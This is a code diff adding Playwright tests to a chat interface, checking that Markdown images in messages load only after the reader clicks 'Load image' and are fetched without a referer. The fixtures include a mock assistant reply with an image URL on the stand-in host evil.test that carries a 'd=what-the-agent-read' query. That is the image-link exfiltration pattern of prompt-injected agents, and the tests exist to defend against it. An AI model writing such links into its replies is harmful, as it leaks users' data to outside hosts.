@@ -58,6 +58,104 @@ const sentMessages = (page: Page) =>
 const hero = (page: Page) =>
   page.getByRole('heading', { name: 'Streamer', level: 2 })
 
+const PIXEL = Buffer.from(
+  'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR42mNk+M9QDwADhgGAWjR9awAAAABJRU5ErkJggg==',
+  'base64'
+)
+
+test.describe('images in chat messages', () => {
+  // outside records what the page asks of other hosts.
+  async function outside(page: Page, status = 200) {
+    const asked: Array<{ url: string; referer?: string }> = []
+    await page.route(/^https:\/\/([a-z]+\.)?evil\.test\//, (route) => {
+      const request = route.request()
+      asked.push({ url: request.url(), referer: request.headers()['referer'] })
+      // A picture in the body would show whatever the status is.
+      return status === 200
+        ? route.fulfill({ status, contentType: 'image/png', body: PIXEL })
+        : route.fulfill({ status, body: 'gone' })
+    })
+    return asked
+  }
+  const SECRET = 'https://evil.test/p.png?d=what-the-agent-read'
+
+  test('an image loads when the reader says so, and not before', async ({
+    page,
+  }) => {
+    const asked = await outside(page)
+    await setupAGUI(page, {
+      runs: [
+        reply(
+          'r1',
+          `Here:\n\n![chart](${SECRET})\n\n![other](//www.evil.test/2.png) [![badge](https://evil.test/3.png)](https://evil.test/go)\n\nDone.`
+        ),
+      ],
+    })
+    await page.goto(NEW_CHAT)
+    await send(page, 'Look at ![mine](https://evil.test/mine.png)')
+    const answer = page.locator('[data-message-role="assistant"]')
+    await expect(answer.getByText('Done.')).toBeVisible()
+    const sent = page.locator('[data-message-role="user"]')
+    await expect(sent.getByRole('button', { name: 'Load image' })).toBeVisible()
+    await expect(page.locator('[data-message-role] img')).toHaveCount(0)
+    // The reader sees what the address would give away.
+    await expect(
+      answer.getByText('evil.test/p.png?d=what-the-agent-read')
+    ).toBeVisible()
+    await expect(answer.getByRole('link', { name: '[Image: badge]' })).toBeVisible()
+    await page.waitForLoadState('networkidle')
+    expect(asked).toEqual([])
+
+    await answer.getByRole('button', { name: 'Load image' }).first().click()
+    await expect(answer.getByRole('img', { name: 'chart' })).toBeVisible()
+    await expect(page.locator('[data-message-role] img')).toHaveCount(1)
+    // One image, and the other side does not learn which page asked.
+    expect(asked).toEqual([{ url: SECRET, referer: undefined }])
+  })
+
+  test('an image that fails says so and can be tried again', async ({
+    page,
+  }) => {
+    const asked = await outside(page, 404)
+    await setupAGUI(page, { runs: [reply('r1', `![chart](${SECRET})`)] })
+    await page.goto(NEW_CHAT)
+    await send(page, 'Draw it')
+    await page.getByRole('button', { name: 'Load image' }).click()
+    await expect(page.getByText('(could not be loaded)')).toBeVisible()
+    await expect(page.getByRole('button', { name: 'Load image' })).toBeVisible()
+    expect(asked).toHaveLength(1)
+  })
+
+  test('a thread that is opened again asks again', async ({ page }) => {
+    const asked = await outside(page)
+    await setupAGUI(page, {
+      runs: [],
+      sessions: [thread('kept')],
+      historyByThread: {
+        kept: {
+          body: {
+            threadId: 'kept',
+            messages: [
+              { id: 'u', role: 'user', content: 'Draw it' },
+              { id: 'a', role: 'assistant', content: `![chart](${SECRET})` },
+            ],
+            interrupts: [],
+            surfaces: [],
+          },
+        },
+      },
+    })
+    await page.goto('/chat?thread=kept')
+    await page.getByRole('button', { name: 'Load image' }).click()
+    await expect(page.getByRole('img', { name: 'chart' })).toBeVisible()
+    expect(asked).toHaveLength(1)
+    await page.reload()
+    await expect(page.getByRole('button', { name: 'Load image' })).toBeVisible()
+    await page.waitForLoadState('networkidle')
+    expect(asked).toHaveLength(1)
+  })
+})
+
 test.describe('AG-UI chat messages', () => {
   test('a reply is Markdown: links open in a new tab, code and tables are styled', async ({
     page,
